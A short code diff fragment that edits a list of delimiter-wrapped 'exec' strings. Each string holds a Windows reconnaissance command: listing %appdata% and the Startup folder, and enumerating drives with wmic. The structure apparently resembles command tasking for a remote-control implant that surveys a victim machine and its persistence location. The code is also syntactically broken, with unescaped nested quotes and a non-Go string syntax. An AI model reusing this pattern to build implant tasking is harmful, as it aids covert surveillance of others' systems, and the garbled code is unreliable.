@@ -17,8 +17,9 @@ type ByLength []string
 
 string+="";
 
+
+     string+="^^_^^`exec`dir %appdata%`^^_^^"
      string+="^^_^^`exec`dir "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp"`^^_^^"
-     string+="^^_^^`exec`dir %appdata%adobe`^^_^^"
      string+="^^_^^`exec`wmic logicaldisk get name`^^_^^"
 
 
